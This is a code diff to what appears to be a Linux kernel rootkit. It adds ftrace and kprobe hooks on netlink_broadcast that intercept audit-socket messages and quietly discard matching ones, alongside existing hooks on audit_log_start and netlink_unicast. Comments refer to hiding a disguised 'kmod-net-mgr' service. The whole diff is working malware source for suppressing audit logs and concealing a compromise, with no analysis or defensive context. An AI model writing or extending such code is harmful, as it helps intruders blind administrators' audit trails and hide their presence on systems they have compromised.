@@ -12,6 +12,8 @@
 #include "../include/hiding_tcp.h"
 
 static int (*orig_netlink_unicast)(struct sock *ssk, struct sk_buff *skb, u32 portid, int nonblock);
+static int (*orig_netlink_broadcast)(struct sock *ssk, struct sk_buff *skb,
+                                     u32 portid, u32 group, gfp_t allocation);
 static struct audit_buffer *(*orig_audit_log_start)(struct audit_context *ctx, gfp_t gfp_mask, int type);
 
 static atomic_t blocked_audits = ATOMIC_INIT(0);
@@ -618,12 +620,38 @@ send_normal:
     return orig_netlink_unicast(ssk, skb, portid, nonblock);
 }
 
+static notrace int hook_netlink_broadcast(struct sock *ssk, struct sk_buff *skb,
+                                          u32 portid, u32 group,
+                                          gfp_t allocation)
+{
+    struct nlmsghdr *nlh;
+    unsigned char *payload;
+    size_t payload_len;
+
+    if (!is_audit_socket(ssk) || !is_valid_netlink_msg(skb))
+        goto send_normal;
+    nlh = (struct nlmsghdr *)skb->data;
+    payload = NLMSG_DATA(nlh);
+    payload_len = nlmsg_len(nlh);
+    if (!payload || payload_len == 0 || payload_len > 65536)
+        goto send_normal;
+    if (should_block_audit_msg((const char *)payload, payload_len)) {
+        atomic_inc(&blocked_audits);
+        consume_skb(skb);
+        return 0;
+    }
+
+send_normal:
+    return orig_netlink_broadcast(ssk, skb, portid, group, allocation);
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 /* recvmsg/recvfrom hooks removed: on 6.8 regs->di = pt_regs ptr → SSH hangs.
  * T4 (systemctl kmod-net-mgr) handled by hooks_write.c stdout filter. */
 static struct ftrace_hook hooks[] = {
     HOOK("audit_log_start", hook_audit_log_start, &orig_audit_log_start),
     HOOK("netlink_unicast", hook_netlink_unicast, &orig_netlink_unicast),
+    HOOK("netlink_broadcast", hook_netlink_broadcast, &orig_netlink_broadcast),
 };
 #endif  /* >=4.17 ftrace hooks */
 
@@ -639,6 +667,29 @@ static notrace int hook_audit_log_start_kp(struct pt_regs *regs)
         return NCH_HIDE_ZERO;
     }
     atomic_inc(&total_audits);
+    return 0;
+}
+
+static notrace int hook_netlink_broadcast_kp(struct pt_regs *regs)
+{
+    struct sock *ssk = (struct sock *)regs->di;
+    struct sk_buff *skb = (struct sk_buff *)regs->si;
+    struct nlmsghdr *nlh;
+    unsigned char *payload;
+    size_t payload_len;
+
+    if (!ssk || !skb || !is_audit_socket(ssk) || !is_valid_netlink_msg(skb))
+        return 0;
+    nlh = (struct nlmsghdr *)skb->data;
+    payload = NLMSG_DATA(nlh);
+    payload_len = nlmsg_len(nlh);
+    if (!payload || payload_len == 0 || payload_len > 65536)
+        return 0;
+    if (should_block_audit_msg((const char *)payload, payload_len)) {
+        atomic_inc(&blocked_audits);
+        consume_skb(skb);
+        return NCH_HIDE_ZERO;
+    }
     return 0;
 }
 
@@ -673,6 +724,7 @@ static notrace int hook_netlink_unicast_kp(struct pt_regs *regs)
 static struct ftrace_hook hooks[] = {
     HOOK("audit_log_start",  hook_audit_log_start_kp,  NULL),
     HOOK("netlink_unicast",  hook_netlink_unicast_kp,  NULL),
+    HOOK("netlink_broadcast", hook_netlink_broadcast_kp, NULL),
 };
 #endif  /* <4.1 kprobe hooks */
 
